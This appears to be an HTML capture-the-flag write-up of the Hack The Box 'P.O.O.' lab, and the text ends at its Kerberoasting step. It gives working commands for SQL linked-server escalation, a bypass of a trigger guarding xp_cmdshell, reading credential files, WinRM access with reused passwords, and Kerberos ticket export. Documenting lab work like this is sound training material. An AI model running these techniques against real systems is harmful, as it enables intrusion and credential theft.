@@ -1,0 +1,449 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>P.O.O. (HTB Pro Labs) | Ha1qal</title>
+<meta name="description" content="From an exposed .DS_Store to linked SQL servers, IPv6 WinRM, Kerberoasting and the domain controller.">
+<meta name="theme-color" content="#0d111c">
+<meta name="color-scheme" content="dark">
+<link rel="canonical" href="https://ha1qal.github.io/portfolio/writeups/htb-poo/">
+<meta property="og:type" content="article"><meta property="og:title" content="P.O.O. (HTB Pro Labs) | Ha1qal"><meta property="og:description" content="From an exposed .DS_Store to linked SQL servers, IPv6 WinRM, Kerberoasting and the domain controller."><meta property="og:image" content="https://ha1qal.github.io/portfolio/assets/og.jpg"><meta property="og:url" content="https://ha1qal.github.io/portfolio/writeups/htb-poo/">
+<meta name="twitter:card" content="summary_large_image">
+<link rel="icon" href="/portfolio/assets/icon.svg" type="image/svg+xml">
+<link rel="preload" href="/portfolio/assets/zen-maru-700.woff2" as="font" type="font/woff2" crossorigin>
+<link rel="stylesheet" href="/portfolio/assets/site.2d4c7321.css">
+<link rel="alternate" type="application/rss+xml" title="Ha1qal" href="/portfolio/feed.xml">
+<script src="/portfolio/assets/site.4e677d00.js" defer></script>
+<script type="speculationrules">{"prefetch":[{"where":{"href_matches":"/portfolio/*/"},"eagerness":"moderate"}]}</script>
+</head>
+<body>
+<a class="skip" href="#main">Skip to content</a>
+<header class="top"><nav aria-label="Main"><a class="brand" href="/portfolio/"><img src="/portfolio/assets/icon.svg" width="26" height="26" alt="">Ha1qal</a><a href="/portfolio/writeups/" aria-current="page">Writeups</a><a href="/portfolio/notes/">Notes</a><a href="/portfolio/about/">About</a></nav></header>
+<main id="main">
+<article class="wide"><header><p class="meta"><a href="/portfolio/writeups/#prolabs">HTB Pro Labs</a></p><h1>P.O.O.</h1><p class="lede">From an exposed .DS_Store to linked SQL servers, IPv6 WinRM, Kerberoasting and the domain controller.</p><p class="meta">Pentest<i></i><time datetime="2026-11-08">8 Nov 2026</time><i></i>12 min read</p></header>
+<details class="toc"><summary>On this page</summary><nav aria-label="On this page"><ol><li><a href="#tldr-attack-chain">TL;DR: Attack chain</a></li><li><a href="#all-five-verified-flags">All five verified flags</a></li><li><a href="#1-enumerate-the-target">1. Enumerate the target</a></li><li><a href="#2-obtain-sql-credentials-and-flag-1">2. Obtain SQL credentials and Flag 1</a></li><li><a href="#3-exploit-sql-linked-server-trust-to-become-sa-flag-2">3. Exploit SQL linked-server trust to become sa (Flag 2)</a></li><li><a href="#4-from-sql-sysadmin-to-windows-command-execution">4. From SQL sysadmin to Windows command execution</a></li><li><a href="#5-a-different-sql-execution-identity-reveals-webconfig">5. A different SQL execution identity reveals web.config</a></li><li><a href="#6-verify-basic-authentication-and-recover-flag-3">6. Verify Basic authentication and recover Flag 3</a></li><li><a href="#7-enumerate-ipv6-and-reach-local-administrator-flag-4">7. Enumerate IPv6 and reach local Administrator (Flag 4)</a></li><li><a href="#8-investigate-active-directory-account-relationships">8. Investigate Active Directory account relationships</a></li><li><a href="#9-discover-a-kerberoastable-spn-owned-by-p00_adm">9. Discover a Kerberoastable SPN owned by p00_adm</a></li><li><a href="#10-offline-password-recovery-choose-the-right-dictionary">10. Offline password recovery: choose the right dictionary</a></li><li><a href="#11-verify-p00_adm-authentication-to-ad">11. Verify p00_adm authentication to AD</a></li><li><a href="#12-use-help-desk-genericall-to-take-over-mr3ks">12. Use Help Desk GenericAll to take over mr3ks</a></li><li><a href="#13-verify-domain-controller-access-and-recover-flag-5">13. Verify Domain Controller access and recover Flag 5</a></li><li><a href="#14-what-was-tested-but-did-not-solve-the-machine">14. What was tested but did not solve the machine?</a></li><li><a href="#15-reusable-solving-methodology">15. Reusable solving methodology</a></li><li><a href="#conclusion">Conclusion</a></li></ol></nav></details><div class="prose">
+<p><strong>Target:</strong> <code>10.13.38.11</code><br><strong>Host:</strong> <code>COMPATIBILITY</code><br><strong>AD domain:</strong> <code>intranet.poo</code><br><strong>Outcome:</strong> <strong>5/5 flags recovered</strong> from the live lab instance<br><strong>Scope:</strong> Authorized Hack The Box lab only</p>
+<blockquote>
+<p>This guide documents the attack chain <strong>we actually verified</strong>. The descriptions explain what each command demonstrates. Do not reuse the credential or administrative-changing techniques on systems you do not own or have explicit permission to test.</p>
+</blockquote>
+<h2 id="tldr-attack-chain"><a href="#tldr-attack-chain">TL;DR: Attack chain</a></h2>
+<div class="code"><div class="bar"><span></span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>IIS 10.0 / HTTP :80
+  |
+  +-- Exposed .DS_Store --&gt; discovered /dev/ paths
+  |     +-- poo_connection.txt --&gt; SQL credentials + Flag 1
+  |
+MSSQL :1433 (external_user)
+  |
+  +-- Linked server POO_CONFIG (internal_user)
+        +-- Linked back to POO_PUBLIC (sa) --&gt; Flag 2
+              |
+              +-- xp_cmdshell --&gt; MSSQL service identity
+              +-- Python external scripts --&gt; read protected web.config
+                    +-- reused Administrator password
+                          +-- HTTP Basic /admin/ --&gt; Flag 3
+                          +-- IPv6 WinRM :5985 --&gt; local Administrator --&gt; Flag 4
+                                |
+                                +-- Domain enumeration
+                                +-- SYSTEM Kerberos service-ticket request
+                                      +-- p00_adm SPN (RC4)
+                                      +-- offline Kerberoasting
+                                      +-- p00_adm password
+                                            +-- P00 Help Desk GenericAll over mr3ks
+                                                  +-- Reset mr3ks password
+                                                  +-- DC C$ access
+                                                  +-- mr3ks Desktop --&gt; Flag 5</code></pre></div>
+<h2 id="all-five-verified-flags"><a href="#all-five-verified-flags">All five verified flags</a></h2>
+<div class="table" tabindex="0"><table><thead><tr><th>#</th><th>Where it was recovered</th><th>Flag</th></tr></thead><tbody><tr><td>1</td><td>Exposed development SQL configuration</td><td><code>POO{REDACTED}</code></td></tr><tr><td>2</td><td>SQL flag table after linked-server escalation</td><td><code>POO{REDACTED}</code></td></tr><tr><td>3</td><td>IIS <code>/admin/</code>, after recovering its Basic authentication password</td><td><code>POO{REDACTED}</code></td></tr><tr><td>4</td><td>Local Administrator desktop on <code>COMPATIBILITY</code></td><td><code>POO{REDACTED}</code></td></tr><tr><td>5</td><td><code>mr3ks</code> desktop on the Domain Controller</td><td><code>POO{REDACTED}</code></td></tr></tbody></table></div>
+<hr>
+<h2 id="1-enumerate-the-target"><a href="#1-enumerate-the-target">1. Enumerate the target</a></h2>
+<p>Start with basic service discovery:</p>
+<div class="code"><div class="bar"><span>bash</span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code><span class="hljs-built_in">sudo</span> nmap <span class="hljs-attr">-sVC</span> 10.13.38.11</code></pre></div>
+<p>Our scan identified:</p>
+<div class="table" tabindex="0"><table><thead><tr><th>Port</th><th>Service</th><th>Observation</th></tr></thead><tbody><tr><td>TCP 80</td><td>HTTP</td><td>Microsoft IIS 10.0</td></tr><tr><td>TCP 1433</td><td>MSSQL</td><td>Microsoft SQL Server 2017, 14.0.2056</td></tr></tbody></table></div>
+<p><strong>Why it matters:</strong> IIS might expose information about the application; SQL Server could provide a second point of entry. Enumeration determines which attack surfaces actually exist instead of guessing.</p>
+<h3 id="exposed-ds_store-metadata"><a href="#exposed-ds_store-metadata">Exposed <code>.DS_Store</code> metadata</a></h3>
+<div class="code"><div class="bar"><span>bash</span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>curl <span class="hljs-attr">-i</span> http://10.13.38.11/.DS_Store</code></pre></div>
+<p><code>.DS_Store</code> is metadata produced by macOS Finder. It can list directory and file names even when no web directory index is shown. We parsed the actual leaked metadata and found <code>admin</code>, <code>dev</code>, and nested folders; importantly, we <strong>did not guess</strong> the following directory names:</p>
+<div class="code"><div class="bar"><span></span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>/dev/304c0c90fbc6520610abbf378e2339d1/
+/dev/dca66d38fd916317687e1390a420c3fc/</code></pre></div>
+<p>The nested <code>.DS_Store</code> files referenced directories including <code>db</code>, <code>src</code>, <code>core</code>, and <code>include</code>.</p>
+<p><strong>General lesson:</strong> Look for exposed metadata and configuration artifacts first; simple disclosure can lead to credential access.</p>
+<hr>
+<h2 id="2-obtain-sql-credentials-and-flag-1"><a href="#2-obtain-sql-credentials-and-flag-1">2. Obtain SQL credentials and Flag 1</a></h2>
+<p>We found a known database connection file in the second development directory:</p>
+<div class="code"><div class="bar"><span>bash</span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>curl <span class="hljs-attr">-sS</span> \
+  http://10.13.38.11/dev/dca66d38fd916317687e1390a420c3fc/db/poo_connection.txt</code></pre></div>
+<p>Relevant verified contents:</p>
+<div class="code"><div class="bar"><span>ini</span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code><span class="hljs-attr">SERVER</span>=10.13.38.11
+<span class="hljs-attr">USERID</span>=external_user
+<span class="hljs-attr">DBNAME</span>=POO_PUBLIC
+USERPWD=<span class="hljs-comment">#p00Public3xt3rnalUs3r#</span></code></pre></div>
+<p>It also contained:</p>
+<div class="code"><div class="bar"><span></span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>POO{REDACTED}</code></pre></div>
+<p><strong>Flag 1 recovered.</strong></p>
+<p>This is a <strong>sensitive-file information disclosure</strong>: a publicly served development text file revealed database credentials.</p>
+<blockquote>
+<p>We later compared the corresponding <code>poo_connection.txt</code> files in both development directories with <code>fc /b</code>; the contents were identical. There was no need to repeat that branch.</p>
+</blockquote>
+<hr>
+<h2 id="3-exploit-sql-linked-server-trust-to-become-sa-flag-2"><a href="#3-exploit-sql-linked-server-trust-to-become-sa-flag-2">3. Exploit SQL linked-server trust to become <code>sa</code> (Flag 2)</a></h2>
+<p>Connect using the discovered SQL login:</p>
+<div class="code"><div class="bar"><span>bash</span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>impacket-mssqlclient <span class="hljs-string">&#x27;external_user@10.13.38.11&#x27;</span> <span class="hljs-attr">-db</span> POO_PUBLIC</code></pre></div>
+<p>Enter the password from the connection file when prompted.</p>
+<h3 id="understand-the-sql-identity-chain"><a href="#understand-the-sql-identity-chain">Understand the SQL identity chain</a></h3>
+<p>Our SQL enumeration showed a linked server named <code>COMPATIBILITY\POO_CONFIG</code>. In the Impacket SQL prompt:</p>
+<div class="code"><div class="bar"><span></span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>use_link [COMPATIBILITY\POO_CONFIG]</code></pre></div>
+<p>We observed the SQL identity <code>internal_user</code>. That instance linked back to the public SQL instance:</p>
+<div class="code"><div class="bar"><span></span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>use_link [COMPATIBILITY\POO_PUBLIC]</code></pre></div>
+<p>The identity on the second hop was <code>sa</code>.</p>
+<p>Confirm with a <strong>fresh query</strong>:</p>
+<div class="code"><div class="bar"><span>sql</span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code><span class="hljs-keyword">SELECT</span> <span class="hljs-built_in">SYSTEM_USER</span> <span class="hljs-keyword">AS</span> login_name,
+       IS_SRVROLEMEMBER(<span class="hljs-string">&#x27;sysadmin&#x27;</span>) <span class="hljs-keyword">AS</span> is_sysadmin;</code></pre></div>
+<p><strong>Observed:</strong> <code>sa</code>, <code>1</code>.</p>
+<p>The relevant problem was misconfigured <strong>linked-server security context mapping</strong>:</p>
+<div class="code"><div class="bar"><span></span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>external_user @ POO_PUBLIC
+   -&gt; internal_user @ POO_CONFIG
+       -&gt; sa @ POO_PUBLIC</code></pre></div>
+<p>A linked server lets SQL Server execute queries against another instance. Whether that is safe depends on which credentials the link uses. A low-privilege account must not be able to follow a path that maps back to <code>sa</code>.</p>
+<p>We found and queried a SQL flag table, recovering:</p>
+<div class="code"><div class="bar"><span></span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>POO{REDACTED}</code></pre></div>
+<p><strong>Flag 2 recovered.</strong></p>
+<h3 id="working-sql-client-syntax"><a href="#working-sql-client-syntax">Working SQL client syntax</a></h3>
+<p>The backslash in the linked-server name matters; the syntax that worked in our Impacket client was:</p>
+<div class="code"><div class="bar"><span></span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>use_link [COMPATIBILITY\POO_CONFIG]
+use_link [COMPATIBILITY\POO_PUBLIC]</code></pre></div>
+<p>Our first long-running Impacket session later stopped returning the correct query results. A <strong>fresh connection</strong>, followed by the same two links, resolved it. We verified each context using distinct marker queries (<code>111222</code>, <code>333444</code>, <code>555666</code>) before continuing.</p>
+<hr>
+<h2 id="4-from-sql-sysadmin-to-windows-command-execution"><a href="#4-from-sql-sysadmin-to-windows-command-execution">4. From SQL sysadmin to Windows command execution</a></h2>
+<p>SQL <code>sa</code> is <strong>not automatically Windows Administrator</strong>. We used <code>xp_cmdshell</code> to determine the operating-system identity associated with the SQL Server service.</p>
+<p>A server-level DDL trigger named <code>ALERT_xp_cmdshell</code> blocked enabling the feature when it detected the literal strings <code>sp_configure</code> and <code>xp_cmdshell</code> together in the configuration SQL. In this specific lab, we constructed the option name dynamically so the trigger&#39;s string check did not match:</p>
+<div class="code"><div class="bar"><span>sql</span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code><span class="hljs-keyword">EXEC</span> (<span class="hljs-string">&#x27;EXEC (&#x27;&#x27;DECLARE @cfg sysname = N&#x27;&#x27;&#x27;&#x27;xp_&#x27;&#x27;&#x27;&#x27; + N&#x27;&#x27;&#x27;&#x27;cmdshell&#x27;&#x27;&#x27;&#x27;; EXEC sys.sp_configure N&#x27;&#x27;&#x27;&#x27;show advanced options&#x27;&#x27;&#x27;&#x27;, 1; RECONFIGURE; EXEC sys.sp_configure @cfg, 1; RECONFIGURE;&#x27;&#x27;) AT [COMPATIBILITY\POO_PUBLIC]&#x27;</span>) <span class="hljs-keyword">AT</span> [COMPATIBILITY\POO_CONFIG];</code></pre></div>
+<p>With the <code>sa</code> linked context selected:</p>
+<div class="code"><div class="bar"><span></span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>xp_cmdshell whoami
+xp_cmdshell whoami /priv</code></pre></div>
+<p>The observed Windows identity was:</p>
+<div class="code"><div class="bar"><span></span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>nt service\mssql$poo_public</code></pre></div>
+<p>The service token had <code>SeImpersonatePrivilege</code> enabled, but <strong>we had not obtained local SYSTEM</strong>. Attempts to stage a PrintSpoofer payload were prevented by Microsoft Defender <em>before execution</em>, so this did <strong>not</strong> prove the vulnerability worked or failed on the machine. We stopped that path instead of treating blocked transfers as exploitation results.</p>
+<p><strong>Lesson:</strong> Always distinguish the SQL login, its mapped SQL permissions, and the Windows account actually executing external commands.</p>
+<hr>
+<h2 id="5-a-different-sql-execution-identity-reveals-webconfig"><a href="#5-a-different-sql-execution-identity-reveals-webconfig">5. A different SQL execution identity reveals <code>web.config</code></a></h2>
+<p>We knew the web root contained:</p>
+<div class="code"><div class="bar"><span></span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>C:\inetpub\wwwroot\web.config</code></pre></div>
+<p>But:</p>
+<div class="code"><div class="bar"><span></span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>xp_cmdshell type C:\inetpub\wwwroot\web.config</code></pre></div>
+<p>returned:</p>
+<div class="code"><div class="bar"><span></span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>Access is denied.</code></pre></div>
+<p>The key insight was to check a <strong>different execution mechanism</strong>. SQL Server Machine Learning Services allowed Python external scripts:</p>
+<div class="code"><div class="bar"><span>sql</span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code><span class="hljs-keyword">SELECT</span> name, value_in_use
+<span class="hljs-keyword">FROM</span> sys.configurations
+<span class="hljs-keyword">WHERE</span> name <span class="hljs-operator">=</span> <span class="hljs-string">&#x27;external scripts enabled&#x27;</span>;</code></pre></div>
+<p><strong>Observed:</strong> <code>1</code>.</p>
+<p>First verify Python and reliable result delivery:</p>
+<div class="code"><div class="bar"><span>sql</span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code><span class="hljs-keyword">EXEC</span> sp_execute_external_script
+    <span class="hljs-variable">@language</span><span class="hljs-operator">=</span>N<span class="hljs-string">&#x27;Python&#x27;</span>,
+    <span class="hljs-variable">@script</span><span class="hljs-operator">=</span>N<span class="hljs-string">&#x27;import pandas as pd; OutputDataSet=pd.DataFrame({&quot;marker&quot;:[&quot;PYTHON_OK_42&quot;]})&#x27;</span>
+<span class="hljs-keyword">WITH</span> <span class="hljs-keyword">RESULT</span> SETS ((marker NVARCHAR(<span class="hljs-number">50</span>)));</code></pre></div>
+<p><strong>Observed:</strong> <code>PYTHON_OK_42</code>.</p>
+<h3 id="read-the-protected-file-through-python"><a href="#read-the-protected-file-through-python">Read the protected file through Python</a></h3>
+<p>The following query returns one file line per SQL row, avoiding truncation:</p>
+<div class="code"><div class="bar"><span>sql</span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code><span class="hljs-keyword">EXEC</span> sp_execute_external_script
+    <span class="hljs-variable">@language</span><span class="hljs-operator">=</span>N<span class="hljs-string">&#x27;Python&#x27;</span>,
+    <span class="hljs-variable">@script</span><span class="hljs-operator">=</span>N<span class="hljs-string">&#x27;import pandas as pd; s=open(r&quot;C:\inetpub\wwwroot\web.config&quot;,encoding=&quot;utf-8-sig&quot;).read(); OutputDataSet=pd.DataFrame([(i+1,x) for i,x in enumerate(s.splitlines())],columns=[&quot;line_no&quot;,&quot;line_text&quot;])&#x27;</span>
+<span class="hljs-keyword">WITH</span> <span class="hljs-keyword">RESULT</span> SETS ((line_no <span class="hljs-type">INT</span>, line_text NVARCHAR(<span class="hljs-number">512</span>)));</code></pre></div>
+<p><strong>CONFIRMED:</strong> Python could read the file that <code>xp_cmdshell</code> could not. The Python environment reported a different account context (<code>POO_PUBLIC01</code>); environment variables alone are not definitive token proof, but file access was directly demonstrated.</p>
+<p>The actual XML contained a <strong>commented-out</strong> forms authentication block with:</p>
+<div class="code"><div class="bar"><span>xml</span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code><span class="hljs-tag">&lt;<span class="hljs-name">authentication</span> <span class="hljs-attr">mode</span>=<span class="hljs-string">&quot;Forms&quot;</span>&gt;</span>
+    <span class="hljs-tag">&lt;<span class="hljs-name">forms</span> <span class="hljs-attr">name</span>=<span class="hljs-string">&quot;login&quot;</span> <span class="hljs-attr">loginUrl</span>=<span class="hljs-string">&quot;/admin&quot;</span>&gt;</span>
+        <span class="hljs-tag">&lt;<span class="hljs-name">credentials</span> <span class="hljs-attr">passwordFormat</span>=<span class="hljs-string">&quot;Clear&quot;</span>&gt;</span>
+            <span class="hljs-tag">&lt;<span class="hljs-name">user</span>
+                <span class="hljs-attr">name</span>=<span class="hljs-string">&quot;Administrator&quot;</span>
+                <span class="hljs-attr">password</span>=<span class="hljs-string">&quot;EverybodyWantsToWorkAtP.O.O.&quot;</span>
+            /&gt;</span>
+        <span class="hljs-tag">&lt;/<span class="hljs-name">credentials</span>&gt;</span>
+    <span class="hljs-tag">&lt;/<span class="hljs-name">forms</span>&gt;</span>
+<span class="hljs-tag">&lt;/<span class="hljs-name">authentication</span>&gt;</span></code></pre></div>
+<p><strong>Crucial distinction:</strong> It was inside an XML comment, so this did not mean IIS was currently using Forms authentication. It was only evidence of an exposed credential pair.</p>
+<hr>
+<h2 id="6-verify-basic-authentication-and-recover-flag-3"><a href="#6-verify-basic-authentication-and-recover-flag-3">6. Verify Basic authentication and recover Flag 3</a></h2>
+<p>We already knew <code>/admin/</code> returned HTTP 401 with a Basic authentication challenge. We tested <strong>one specific credential pair</strong>, not a list of guessed passwords:</p>
+<div class="code"><div class="bar"><span>bash</span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>curl <span class="hljs-attr">--basic</span> <span class="hljs-attr">-i</span> \
+  <span class="hljs-attr">-u</span> <span class="hljs-string">&#x27;Administrator:EverybodyWantsToWorkAtP.O.O.&#x27;</span> \
+  <span class="hljs-string">&#x27;http://10.13.38.11/admin/&#x27;</span></code></pre></div>
+<p><strong>Observed:</strong> HTTP <code>200 OK</code> and:</p>
+<div class="code"><div class="bar"><span></span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>POO{REDACTED}</code></pre></div>
+<p><strong>Flag 3 recovered.</strong></p>
+<p>This verified the credential for the <strong>IIS Basic authentication endpoint</strong>, not yet Windows or Active Directory. We kept those authentication boundaries separate.</p>
+<hr>
+<h2 id="7-enumerate-ipv6-and-reach-local-administrator-flag-4"><a href="#7-enumerate-ipv6-and-reach-local-administrator-flag-4">7. Enumerate IPv6 and reach local Administrator (Flag 4)</a></h2>
+<p>Our original network scan used IPv4. From SQL command execution:</p>
+<div class="code"><div class="bar"><span></span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>xp_cmdshell ipconfig</code></pre></div>
+<p>The target itself reported:</p>
+<div class="code"><div class="bar"><span></span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>IPv4: 10.13.38.11
+IPv6: dead:beef::1001
+Additional IPv6: dead:beef::6f96:264b:4a28:90d1
+Internal IPv4: 172.20.128.101</code></pre></div>
+<p>Because <code>dead:beef::1001</code> was directly reported on the <strong>same target host</strong>, we could check it without expanding to a new system.</p>
+<p>Check the Kali route:</p>
+<div class="code"><div class="bar"><span>bash</span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>ip <span class="hljs-attr">-6</span> route get dead:beef::1001</code></pre></div>
+<p><strong>Observed:</strong> routed through HTB VPN <code>tun0</code>.</p>
+<p>Then check exactly two WinRM ports:</p>
+<div class="code"><div class="bar"><span>bash</span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>nmap <span class="hljs-attr">-6</span> <span class="hljs-attr">-Pn</span> <span class="hljs-attr">-sT</span> <span class="hljs-attr">-n</span> <span class="hljs-attr">-p</span> 5985,5986 <span class="hljs-attr">--reason</span> dead:beef::1001</code></pre></div>
+<p><strong>Observed:</strong> TCP <code>5985</code> open; TCP <code>5986</code> filtered.</p>
+<p>Validate the HTTP endpoint:</p>
+<div class="code"><div class="bar"><span>bash</span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>curl <span class="hljs-attr">-g</span> <span class="hljs-attr">-i</span> <span class="hljs-attr">--noproxy</span> <span class="hljs-string">&#x27;*&#x27;</span> \
+  <span class="hljs-string">&#x27;http://[dead:beef::1001]:5985/wsman&#x27;</span></code></pre></div>
+<p><strong>Observed:</strong> HTTP <code>405</code> with <code>Allow: POST</code>, consistent with WinRM.</p>
+<p>Evil-WinRM used a hostname mapped to the authorized IPv6 address:</p>
+<div class="code"><div class="bar"><span>bash</span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code><span class="hljs-built_in">echo</span> <span class="hljs-string">&#x27;dead:beef::1001 poo-winrm-v6&#x27;</span> | <span class="hljs-built_in">sudo</span> <span class="hljs-built_in">tee</span> <span class="hljs-attr">-a</span> /etc/hosts
+evil-winrm <span class="hljs-attr">-i</span> poo-winrm-v6 <span class="hljs-attr">-u</span> Administrator</code></pre></div>
+<p>Enter the previously recovered IIS password when prompted.</p>
+<p><strong>Observed:</strong> WinRM connection succeeded. In PowerShell:</p>
+<div class="code"><div class="bar"><span>powershell</span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>whoami
+hostname
+whoami /groups</code></pre></div>
+<p>Returned:</p>
+<div class="code"><div class="bar"><span></span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>compatibility\administrator
+COMPATIBILITY
+BUILTIN\Administrators
+Mandatory Label\High Mandatory Level</code></pre></div>
+<p>We had now verified a <strong>high-integrity local Administrator</strong> session on <code>COMPATIBILITY</code>.</p>
+<p>Read the fourth flag:</p>
+<div class="code"><div class="bar"><span>powershell</span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code><span class="hljs-built_in">Get-Content</span> C:\Users\Administrator\Desktop\flag.txt</code></pre></div>
+<p>Result:</p>
+<div class="code"><div class="bar"><span></span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>POO{REDACTED}</code></pre></div>
+<p><strong>Flag 4 recovered.</strong></p>
+<p><strong>Lesson:</strong> Investigate both IPv4 and IPv6, but only addresses confirmed to belong to the scoped target.</p>
+<hr>
+<h2 id="8-investigate-active-directory-account-relationships"><a href="#8-investigate-active-directory-account-relationships">8. Investigate Active Directory account relationships</a></h2>
+<p>The host was domain joined to <code>intranet.poo</code>. Read-only account and group enumeration showed:</p>
+<div class="code"><div class="bar"><span></span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>p00_dev   -&gt; Domain Users
+p00_adm   -&gt; Domain Users, P00 Help Desk
+mr3ks     -&gt; Domain Admins</code></pre></div>
+<p>Useful commands (via the domain-joined host):</p>
+<div class="code"><div class="bar"><span>powershell</span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>net user p00_dev /domain
+net user p00_adm /domain
+net <span class="hljs-built_in">group</span> <span class="hljs-string">&#x27;P00 Help Desk&#x27;</span> /domain
+net <span class="hljs-built_in">group</span> <span class="hljs-string">&#x27;Domain Admins&#x27;</span> /domain</code></pre></div>
+<p>We inspected the directory&#39;s access control entries for those specific objects. The important observation on <code>mr3ks</code> was:</p>
+<div class="code"><div class="bar"><span></span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>TARGET=mr3ks
+ACE=Allow RIGHTS=GenericAll INHERITED=False</code></pre></div>
+<p>The ACE belonged to <code>P00 Help Desk</code> (group SID <code>S-1-5-21-2413924783-1155145064-2969042445-1108</code>).</p>
+<p><strong>What <code>GenericAll</code> means:</strong> The group was granted broad control over the <code>mr3ks</code> AD user object. <strong>But finding an ACE is not the same as possessing the group&#39;s identity.</strong> Our Windows session was local Administrator, not <code>p00_adm</code>. We needed <code>p00_adm</code> credentials to exercise the delegated permission.</p>
+<hr>
+<h2 id="9-discover-a-kerberoastable-spn-owned-by-p00_adm"><a href="#9-discover-a-kerberoastable-spn-owned-by-p00_adm">9. Discover a Kerberoastable SPN owned by <code>p00_adm</code></a></h2>
+<p>Our targeted domain SPN query, run under the local machine&#39;s SYSTEM context, revealed:</p>
+<div class="code"><div class="bar"><span></span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>CN=p00_adm,CN=Users,DC=intranet,DC=poo
+    cyber_audit/intranet.poo:443</code></pre></div>
+<p>Why an SPN matters: a Kerberos client can request a service ticket for that service. The encrypted service-ticket body is protected with a key derived from the service account&#39;s credentials. Weak passwords can sometimes be tested <strong>offline</strong> against a captured ticket. This technique is called <strong>Kerberoasting</strong>.</p>
+<p>The machine&#39;s SYSTEM logon session was <code>0x3e7</code>. We requested one ticket for the confirmed SPN:</p>
+<div class="code"><div class="bar"><span>powershell</span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>klist <span class="hljs-literal">-li</span> <span class="hljs-number">0</span>x3e7 get cyber_audit/intranet.poo:<span class="hljs-number">443</span>
+klist <span class="hljs-literal">-li</span> <span class="hljs-number">0</span>x3e7 tickets</code></pre></div>
+<p>Verified output included:</p>
+<div class="code"><div class="bar"><span></span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>Client: compatibility$ @ INTRANET.POO
+Server: cyber_audit/intranet.poo:443 @ INTRANET.POO
+KerbTicket Encryption Type: RSADSI RC4-HMAC(NT)
+Session Key Type: AES-256-CTS-HMAC-SHA1-96</code></pre></div>
+<p><strong>Important:</strong> The service ticket&#39;s <code>RC4-HMAC</code> encryption is what determined the offline hash mode; it is different from the AES session key.</p>
+<h3 id="export-the-kerberos-ap-req"><a href="#export-the-kerberos-ap-req">Export the Kerberos AP-REQ</a></h3>
+<p>A short PowerShell script executed as SYSTEM through a temporary scheduled task used:</p>
+<div class="code"><div class="bar"><span>powershell</span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code><span class="hljs-built_in">Add-Type</span> <span class="hljs-literal">-AssemblyName</span> System.IdentityModel
+<span class="hljs-variable">$ticket</span> = <span class="hljs-built_in">New-Object</span> System.IdentityModel.Tokens.KerberosRequestorSecurityToken(
+    <span class="hljs-string">&#x27;cyber_audit/intranet.poo:443&#x27;</span>
+)
+<span class="hljs-variable">$bytes</span> = <span class="hljs-variable">$ticket</span>.GetRequest()
+[<span class="hljs-type">IO.File</span>]::WriteAllText(
+    <span class="hljs-string">&#x27;C:\Windows\Temp\poo-kerb.b64&#x27;</span>,
+    [<span class="hljs-type">Convert</span>]::ToBase64String(<span class="hljs-variable">$bytes</span>)
+)</code></pre></div>
+<p>We <strong>verified</strong> the task executed as SYSTEM, and that the ticket export returned <code>OK BYTES=1810</code>. After downloading the file using Evil-WinRM (the working method was <code>cd C:/Windows/Temp</code> followed by a relative <code>download poo-kerb.b64 ...</code>), we verified the bytes on Kali:</p>
+<div class="code"><div class="bar"><span>bash</span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>python3 - &lt;&lt;<span class="hljs-string">&#x27;PY&#x27;</span>
+import <span class="hljs-built_in">base64</span>
+from pathlib import Path
+raw = base64.b64decode(Path(<span class="hljs-string">&#x27;p00_adm_apreq.b64&#x27;</span>).read_text().strip(), validate=True)
+<span class="hljs-built_in">print</span>(<span class="hljs-string">&#x27;Decoded bytes:&#x27;</span>, len(raw))
+<span class="hljs-built_in">print</span>(<span class="hljs-string">&#x27;First 16 bytes:&#x27;</span>, raw[:16].hex())
+assert len(raw) == 1810
+PY</code></pre></div>
+<p><strong>Observed:</strong> <code>1810</code> bytes, opening with <code>6082070e06092a864886f71201020201</code>.</p>
+<h3 id="parse-the-ticket-and-prepare-hashcat-mode-13100"><a href="#parse-the-ticket-and-prepare-hashcat-mode-13100">Parse the ticket and prepare Hashcat mode 13100</a></h3>
